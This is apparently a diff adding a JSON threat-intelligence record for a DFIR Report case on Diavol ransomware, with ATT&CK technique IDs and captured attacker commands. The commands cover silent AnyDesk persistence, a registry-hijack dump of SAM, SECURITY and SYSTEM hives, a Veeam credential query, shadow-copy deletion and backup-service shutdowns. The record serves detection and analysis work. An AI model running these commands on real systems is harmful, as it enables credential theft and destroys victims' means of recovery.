@@ -1,0 +1,285 @@
+{
+ "id": "2021-12-13-dfir-report-diavol-ransomware",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Diavol Ransomware",
+ "url": "https://thedfirreport.com/2021/12/13/diavol-ransomware/",
+ "published": "2021-12-13",
+ "summary": "In the past, threat actors have used BazarLoader to deploy Ryuk and Conti ransomware, as reported on many occasions. In this intrusion, however, a BazarLoader infection resulted in deployment of Diavol Ransomware. First discovered in June 2021, by FortiGuard Labs, Diavol Ransomware has been suspected to be linked to the Wizard Spider threat actor. In […]",
+ "techniques": [
+  "T1566.002",
+  "T1197",
+  "T1558.003",
+  "T1558.004",
+  "T1552.002",
+  "T1021.001",
+  "T1567.002",
+  "T1003",
+  "T1021.002",
+  "T1033",
+  "T1046",
+  "T1055",
+  "T1059.001",
+  "T1069.002",
+  "T1083",
+  "T1134",
+  "T1135",
+  "T1482",
+  "T1486",
+  "T1562.001",
+  "T1078"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Yara",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\temp.dll",
+   "section": "Execution"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\AnyDesk.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c C:\\ProgramData\\AnyDesk.exe --install C:\\ProgramData\\AnyDesk --start-with-win --silent",
+   "program": "cmd.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c echo J9kzQ2Y0qO | C:\\ProgramData\\anydesk.exe --set-password",
+   "program": "cmd.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c C:\\ProgramData\\AnyDesk.exe --get-id",
+   "program": "cmd.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg.exe add hkcu\\software\\classes\\ms-settings\\shell\\open\\command /ve /d \"reg.exe save hklm\\sam c:\\ProgramData\\sam.save\" /f",
+   "program": "reg.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg.exe add hkcu\\software\\classes\\ms-settings\\shell\\open\\command /v \"DelegateExecute\" /f",
+   "program": "reg.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg.exe add hkcu\\software\\classes\\ms-settings\\shell\\open\\command /ve /d \"reg.exe save hklm\\security c:\\ProgramData\\security.save\" /f",
+   "program": "reg.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg.exe add hkcu\\software\\classes\\ms-settings\\shell\\open\\command /ve /d \"reg.exe save hklm\\system c:\\ProgramData\\system.save\" /f",
+   "program": "reg.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg.exe delete hkcu\\software\\classes\\ms-settings /f >nul 2>&1",
+   "program": "reg.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Program Files\\Microsoft SQL Server\\Client SDK\\ODBC\\130\\Tools\\Binn\\sqlcmd.exe\" -S localhost,51341 -E -y0 -Q \"SELECT TOP (1000) [id],[user_name],[password],[usn],[description],[visible],[change_time_utc]FROM [VeeamBackup].[dbo].[Credentials];\"",
+   "program": "sqlcmd.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\system32\\NOTEPAD.EXE\" C:\\Windows\\Microsoft.NET\\Framework\\<version#>\\veeam1.cs.txt",
+   "program": "notepad.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group /domain admins",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"Domain Computers\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts /all_trusts",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"Domain Admins\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"Enterprise admins\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup administrators",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "sqlcmd -E -S localhost -Q \"BACKUP DATABASE master TO DISK='c:\\programdata\\sql\\master.bak'\"",
+   "program": "sqlcmd.exe",
+   "section": "Collection"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "sc config \"Netbackup Legacy Network service\" start= disabled",
+   "program": "sc.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "bcdedit /set {default} recoveryenabled No",
+   "program": "bcdedit.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "vssadmin.exe Delete Shadows /all /quiet",
+   "program": "vssadmin.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic.exe Shadowcopy Delete",
+   "program": "wmic.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop \"Zoolz 2 Service\" /y",
+   "program": "net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop \"Veeam Backup Catalog Data Service\" /y",
+   "program": "net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop \"Symantec System Recovery\" /y",
+   "program": "net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop \"SQLsafe Filter Service\" /y",
+   "program": "net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop \"SQLsafe Backup Service\" /y",
+   "program": "net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop \"SQL Backups\" /y",
+   "program": "net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop \"Acronis VSS Provider\" /y",
+   "program": "net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop VeeamDeploySvc /y",
+   "program": "net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop BackupExecVSSProvider /y",
+   "program": "net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop BackupExecManagementService /y",
+   "program": "net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop BackupExecJobEngine /y",
+   "program": "net.exe",
+   "section": "Impact"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net stop BackupExecDeviceMediaService /y",
+   "program": "net.exe",
+   "section": "Impact"
+  }
+ ]
+}
